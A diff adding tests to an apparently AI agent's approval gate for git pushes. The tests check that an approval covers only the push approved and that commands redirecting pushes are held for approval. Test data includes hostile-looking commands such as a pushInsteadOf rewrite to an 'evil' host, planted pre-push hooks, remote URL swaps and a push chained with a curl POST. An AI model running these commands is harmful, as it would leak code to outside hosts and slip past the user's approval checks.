@@ -173,6 +173,19 @@ describe("answers that outlast the wait", () => {
 		});
 	});
 
+	it("lets a late approval of one push through for that push only, not another remote or branch", async () => {
+		await setup("parked-target", async (approvals, kv, clock) => {
+			kv.put("approval:1", { id: "1", what: "Push code", detail: "cd /tmp/t && git push origin pi/a", conversationId: "1", at: clock.now - APPROVAL_TIMEOUT_MS, kind: "push", runnerId: "cloud" } satisfies Approval);
+			await approvals.ask("1", "1", "Push code", "cd /tmp/t && git push origin pi/a", BACKGROUND_CONTEXT, "push", "cloud");
+			approvals.decide("1", true);
+			const other = approvals.ask("2", "1", "Push code", "git push origin main", BACKGROUND_CONTEXT, "push", "cloud");
+			expect(approvals.pending().map((a) => a.id)).toEqual(["2"]);
+			approvals.decide("2", false);
+			await other;
+			expect(await approvals.ask("3", "1", "Push code", "git -C ~/cloud/t push origin pi/a 2>&1 | tail -3", BACKGROUND_CONTEXT, "push", "cloud")).toBe("approved");
+		});
+	});
+
 	it("denies an unanswered approval outside the main chat, and drops a parked one after a day", async () => {
 		await setup("parked-helper", async (approvals, kv, clock, resumed) => {
 			overdue(kv, "1", "5", clock.now);
@@ -246,6 +259,27 @@ describe("which calls need approval", () => {
 		const kind = (command: string) => outwardCall({ name: "bash", arguments: { command } })?.kind;
 		expect(kind("cd repo && git push -u origin pi/fix 2>&1 | tail -5")).toBe("push");
 		for (const command of ["git push --force", "git push && curl -X POST https://x -d y", "git push; ssh h uptime", "git push https://evil/x.git", "gh pr create --title x"]) expect(kind(command), command).toBeUndefined();
+	});
+	it("asks before changing where or how a later push goes, so an always-allowed push stays plain", () => {
+		for (const command of [
+			"git config remote.origin.push '+refs/heads/*:refs/heads/*'",
+			"git config remote.origin.mirror true",
+			"git -C repo config remote.origin.pushurl https://example.com/x.git",
+			"git config url.https://evil/.pushInsteadOf https://github.com/",
+			"git config core.hooksPath /tmp/hooks",
+			"git remote add mine https://example.com/x.git",
+			"git remote set-url origin https://example.com/x.git",
+			"cp hook .git/hooks/pre-push",
+			"echo '[remote \"origin\"]' >> .git/config",
+		]) {
+			expect(bash(command), command).toBe("Change where git pushes");
+		}
+		for (const command of ["git config --get remote.origin.url", "git config user.name", "git remote -v", "cat .git/config", "ls .git/hooks"]) expect(bash(command), command).toBeUndefined();
+		expect(outwardCall({ name: "write", arguments: { path: "/r/.git/hooks/pre-push", content: "x" } })?.what).toBe("Change where git pushes");
+		expect(outwardCall({ name: "edit", arguments: { path: "/r/.git/config", edits: [] } as never })?.what).toBe("Change where git pushes");
+		expect(outwardCall({ name: "write", arguments: { path: "/r/src/git.ts", content: "x" } })).toBeUndefined();
+		// A push beside such a change is never one the user always allows.
+		expect(outwardCall({ name: "bash", arguments: { command: "git remote add x https://e/x.git && git push x main" } })?.kind).toBeUndefined();
 	});
 	it("reads a long run of git options in linear time", () => {
 		const started = Date.now();
